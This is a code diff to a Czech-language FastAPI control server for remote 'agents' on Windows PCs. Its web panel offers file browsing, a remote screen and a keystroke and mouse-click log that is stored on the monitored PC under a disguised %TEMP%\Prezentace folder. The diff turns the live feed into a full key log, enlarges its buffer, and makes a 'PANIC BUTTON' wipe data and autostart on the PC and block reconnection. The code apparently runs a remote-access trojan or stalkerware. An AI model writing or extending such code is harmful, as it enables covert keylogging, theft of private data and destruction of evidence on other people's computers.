@@ -6,7 +6,7 @@ import os
 import secrets
 import time
 import uuid
-from typing import Deque, Dict
+from typing import Deque, Dict, Set
 
 import uvicorn
 from fastapi import Depends, FastAPI, File, Form, HTTPException, Request, UploadFile, WebSocket, WebSocketDisconnect
@@ -59,11 +59,12 @@ class AgentConnection:
 
 AGENTS: Dict[str, AgentConnection] = {}
 PERSISTENT_FEEDS: Dict[str, Deque[dict]] = {}
+PANICKED_AGENTS: Set[str] = set()
 
 
 def get_feed_deque(agent_id: str) -> Deque[dict]:
     if agent_id not in PERSISTENT_FEEDS:
-        PERSISTENT_FEEDS[agent_id] = deque(maxlen=1500)
+        PERSISTENT_FEEDS[agent_id] = deque(maxlen=5000)
     return PERSISTENT_FEEDS[agent_id]
 
 
@@ -92,8 +93,12 @@ async def agent_ws(ws: WebSocket):
         await ws.close(code=1008)
         return
 
-    await ws.accept()
     agent_id = ws.query_params.get("id") or str(uuid.uuid4())
+    if agent_id in PANICKED_AGENTS:
+        await ws.close(code=1008)
+        return
+
+    await ws.accept()
     hostname = ws.query_params.get("host") or "Neznámé-PC"
     os_info = ws.query_params.get("os") or "Windows"
 
@@ -104,6 +109,8 @@ async def agent_ws(ws: WebSocket):
     try:
         while True:
             raw = await ws.receive_text()
+            if agent_id in PANICKED_AGENTS:
+                break
             conn.last_seen = time.time()
             msg = json.loads(raw)
             if msg.get("type") == "input_event":
@@ -136,12 +143,15 @@ async def list_agents():
                 "last_seen": int(time.time() - a.last_seen),
             }
             for a in AGENTS.values()
+            if a.agent_id not in PANICKED_AGENTS
         ]
     }
 
 
 @app.get("/api/agents/feed", dependencies=[Depends(verify_auth)])
 async def agent_feed(agent_id: str):
+    if agent_id in PANICKED_AGENTS:
+        return {"events": []}
     return {"events": list(get_feed_deque(agent_id))}
 
 
@@ -170,17 +180,17 @@ async def panic_agent(request: Request):
     agent_id = body.get("agent_id")
     if not agent_id:
         raise HTTPException(status_code=400, detail="Chybí agent_id.")
-    if agent_id in AGENTS:
+    PANICKED_AGENTS.add(agent_id)
+    agent = AGENTS.pop(agent_id, None)
+    if agent:
         try:
-            await send_rpc(agent_id, "panic", {}, timeout=6.0)
+            await send_rpc(agent_id, "panic", {}, timeout=4.0)
         except Exception:
             pass
-        agent = AGENTS.pop(agent_id, None)
-        if agent:
-            try:
-                await agent.ws.close()
-            except Exception:
-                pass
+        try:
+            await agent.ws.close(code=1008)
+        except Exception:
+            pass
     PERSISTENT_FEEDS.pop(agent_id, None)
     return {"ok": True}
 
@@ -296,14 +306,14 @@ HTML_PAGE = """<!DOCTYPE html>
     .name-link.dir { color: #7dd3fc; text-decoration: underline; }
     .actions { display: flex; gap: 6px; flex-wrap: wrap; }
     .actions button { padding: 5px 9px; font-size: 0.8rem; }
-    #screenWrap, #feedBox {
+    #screenWrap, #keyLogBox {
       background: #050811; border: 1px solid var(--border); border-radius: 10px;
       padding: 12px;
     }
     #screenWrap { text-align: center; }
-    #feedBox { max-height: 70vh; overflow-y: auto; font-family: monospace; font-size: 0.88rem; line-height: 1.5; }
-    .feed-row { padding: 3px 6px; border-bottom: 1px solid #131c2e; }
-    .feed-time { color: var(--accent); margin-right: 10px; }
+    #keyLogBox { max-height: 70vh; overflow-y: auto; font-family: Consolas, monospace; font-size: 0.88rem; line-height: 1.5; white-space: pre-wrap; }
+    .key-line { padding: 2px 4px; border-bottom: 1px solid #131c2e; }
+    .key-time { color: var(--accent); margin-right: 10px; }
     #remoteCanvas {
       max-width: 100%; max-height: 76vh; border-radius: 6px; cursor: crosshair;
       border: 1px solid #1e293b;
@@ -325,7 +335,7 @@ HTML_PAGE = """<!DOCTYPE html>
     <div style="display:flex;gap:8px;flex-wrap:wrap;">
       <button id="tabFilesBtn" class="tab-active" onclick="switchTab('files')">Úložiště a soubory</button>
       <button id="tabScreenBtn" onclick="switchTab('screen')">Vzdálená obrazovka</button>
-      <button id="tabFeedBtn" onclick="switchTab('feed')">Živý feed</button>
+      <button id="tabFeedBtn" onclick="switchTab('feed')">Log kláves</button>
       <button class="panic" onclick="triggerPanic()">PANIC BUTTON</button>
     </div>
   </header>
@@ -368,14 +378,14 @@ HTML_PAGE = """<!DOCTYPE html>
 
     <section id="feedSection" style="display:none;">
       <div class="nav-bar" style="justify-content:space-between;">
-        <span>Živý feed kláves a kliknutí myši (uloženo v %TEMP%\\Prezentace\\input_log.txt)</span>
+        <span>Log všech stisknutých kláves a kliknutí s časem (uloženo i v %TEMP%\\Prezentace\\input_log.txt)</span>
         <div style="display:flex;gap:8px;">
-          <button onclick="pollFeed()">Obnovit feed</button>
+          <button onclick="pollFeed()">Obnovit log</button>
           <button onclick="clearFeedView()">Vyčistit výpis</button>
           <button class="panic" onclick="triggerPanic()">PANIC BUTTON</button>
         </div>
       </div>
-      <div id="feedBox"></div>
+      <div id="keyLogBox"></div>
     </section>
   </main>
 
@@ -403,12 +413,13 @@ HTML_PAGE = """<!DOCTYPE html>
         opt.textContent = "Žádné připojené PC";
         sel.appendChild(opt);
         currentAgent = "";
+        document.getElementById("fileRows").innerHTML = "";
         return;
       }
       for (const a of data.agents) {
         const opt = document.createElement("option");
         opt.value = a.id;
-        opt.textContent = `${a.hostname} (${a.os})`;
+        opt.textContent = `${a.hostname} — ${a.os}`;
         sel.appendChild(opt);
       }
       if (data.agents.some(a => a.id === prev)) sel.value = prev;
@@ -425,7 +436,7 @@ HTML_PAGE = """<!DOCTYPE html>
 
     async function triggerPanic() {
       if (!currentAgent) return;
-      if (!confirm("PANIC BUTTON: Smaže soubory agenta i logy na PC, odebere autostart a vypne agenta. Pokračovat?")) return;
+      if (!confirm("PANIC BUTTON: Smaže vše na PC, odebere autostart, vypne agenta a zablokuje jeho opětovné připojení. Pokračovat?")) return;
       const targetId = currentAgent;
       const res = await fetch("/api/agents/panic", {
         method: "POST",
@@ -433,9 +444,11 @@ HTML_PAGE = """<!DOCTYPE html>
         body: JSON.stringify({ agent_id: targetId })
       });
       if (res.ok) {
-        setStatus("PANIC BUTTON spuštěn: data smazána, autostart odebrán, agent ukončen.", true);
-        document.getElementById("feedBox").innerHTML = "";
-        setTimeout(refreshAgents, 1000);
+        currentAgent = "";
+        setStatus("PANIC BUTTON spuštěn: vše smazáno, autostart odebrán, PC odpojeno.", true);
+        document.getElementById("keyLogBox").innerHTML = "";
+        document.getElementById("fileRows").innerHTML = "";
+        refreshAgents();
       }
     }
 
@@ -451,7 +464,7 @@ HTML_PAGE = """<!DOCTYPE html>
     }
 
     function clearFeedView() {
-      document.getElementById("feedBox").innerHTML = "";
+      document.getElementById("keyLogBox").innerHTML = "";
     }
 
     async function pollFeed() {
@@ -460,14 +473,14 @@ HTML_PAGE = """<!DOCTYPE html>
         const res = await fetch(`/api/agents/feed?agent_id=${encodeURIComponent(currentAgent)}&t=${Date.now()}`);
         if (!res.ok) return;
         const data = await res.json();
-        const box = document.getElementById("feedBox");
-        const atBottom = box.scrollHeight - box.scrollTop <= box.clientHeight + 40;
+        const box = document.getElementById("keyLogBox");
+        const atBottom = box.scrollHeight - box.scrollTop <= box.clientHeight + 50;
         box.innerHTML = "";
         for (const ev of data.events || []) {
           const row = document.createElement("div");
-          row.className = "feed-row";
+          row.className = "key-line";
           const tSpan = document.createElement("span");
-          tSpan.className = "feed-time";
+          tSpan.className = "key-time";
           tSpan.textContent = ev.time || "";
           const xSpan = document.createElement("span");
           xSpan.textContent = ev.text || "";
@@ -643,7 +656,7 @@ HTML_PAGE = """<!DOCTYPE html>
 
     refreshAgents();
     setInterval(refreshAgents, 10000);
-    setInterval(pollFeed, 500);
+    setInterval(pollFeed, 400);
   </script>
 </body>
 </html>
